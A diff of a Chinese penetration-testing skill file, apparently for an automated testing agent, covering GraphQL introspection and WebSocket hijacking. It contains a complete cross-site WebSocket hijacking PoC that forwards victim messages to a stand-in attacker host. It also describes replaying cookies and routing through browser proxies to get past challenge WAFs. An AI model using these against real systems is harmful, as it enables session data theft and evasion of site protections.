@@ -44,7 +44,7 @@ tags: graphql,websocket,introspection,cswsh,s4
 WS 握手指纹：`Upgrade: websocket`+`Connection: Upgrade`+`Sec-WebSocket-Version: 13` → **101 Switching Protocols + Sec-WebSocket-Accept**（Burp/DevTools 按 101+Upgrade 筛端点）。CSWSH 完整 PoC：`const ws=new WebSocket('wss://target/messages');ws.onopen=()=>ws.send('HI');ws.onmessage=(e)=>fetch('https://atk/?'+encodeURIComponent(e.data));`（测试变量：cookie 随握手、subprotocol 要求）。工具链：wsrepl（auth_plugin 复刻 cookie 刷新）、ws-harness（WS→HTTP 桥，桥后接 sqlmap）、SocketSleuth、WebSocket Turbo Intruder。缺陷补两行：消息层无速率限制（滥用面，受控验证）；生产 `ws://` 明文（MITM 面）。修复判据：token 改 Sec-WebSocket-Protocol/首消息认证/cookie+CSRF 三选一。GraphQL 补：内省禁后 `__type(name:"User")` 已知类型探针；端点来源=JS 与移动 bundle 路由提取。**隐藏参数发现清单**：管理文档有公开文档没有的字段；`additionalProperties:true`；前端请求体比 UI 控件丰富；移动端接口带 role/org/feature-flag 内部字段（命中且影响权限→api-idor 路径）。
 ## v4.8 M6 工具通道兼容性声明
 
-> 口径（loop-core v4.8 纪律 3）：先 probe 后 batch——每个外部工具对目标首次使用前先用小样本探针确认可用性，探针被拦/挂起先切适配通道再批量；探针结果写入交付物工具声明小节。各工具在「挑战型 WAF / 封闭站」下的可用性与适配通道：
+> 通用工具通道、挑战态假阴性与适配方式统一见 `load_skill tool-channels`；本技能只保留专属差异。
 
 - InQL/graphql-cli（introspection 与 schema 枚举）：introspection 流量命中挑战型 WAF 时假阴性——先 probe（单查询 introspection）确认可达；适配通道：channel-snapshot 快照 cookie/UA 复放，或经浏览器通道（mitmproxy↔CDP 上游代理链）带挑战态运行。
 - wscat/websocat（WebSocket 握手与 CSWSH 探针）：握手对 Origin 校验类拦截先 probe 单连接；适配通道：自定义 Origin 头复放（-s/-o 快照态）。
